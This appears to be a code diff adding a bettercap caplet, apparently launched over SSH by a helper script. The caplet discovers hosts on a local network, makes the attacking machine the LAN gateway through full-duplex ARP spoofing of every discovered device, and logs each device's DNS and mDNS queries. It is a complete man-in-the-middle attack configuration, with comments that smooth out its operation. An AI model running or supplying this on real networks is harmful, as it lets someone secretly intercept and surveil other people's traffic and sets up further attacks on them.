@@ -1,0 +1,35 @@
+# bettercap-router.cap
+# Position bettercap as the LAN gateway via ARP spoofing and surface every
+# DNS query from every device on the segment.
+#
+# Loaded by scripts/start_bettercap.sh - the launcher sets
+# arp.spoof.targets via -eval before this caplet is included.
+
+# Host discovery. net.probe auto-starts net.recon as a requirement,
+# so we only call net.probe (calling net.recon on top of it would error
+# with "already running" and abort the rest of the caplet).
+net.probe on
+
+# Brief wait so the host list populates before we start spoofing.
+sleep 5
+
+# ARP spoof: full-duplex (we spoof both the targets AND the gateway) so
+# traffic in both directions flows through us. bettercap auto-enables
+# IPv4 forwarding when arp.spoof on is run.
+set arp.spoof.fullduplex true
+set arp.spoof.skip_restore false
+
+# Spoof every host bettercap discovered on the local /24 against the gateway.
+arp.spoof on
+
+# Sniffer scoped to DNS / mDNS so we don't drown in unrelated traffic.
+# Plain BPF without parens - some libpcap builds reject them in caplets.
+set net.sniff.filter "port 53 or port 5353"
+set net.sniff.local true
+set net.sniff.verbose false
+net.sniff on
+
+# Stream events to stdout so the SSH terminal shows live activity.
+events.stream on
+events.ignore endpoint.new
+events.ignore endpoint.lost
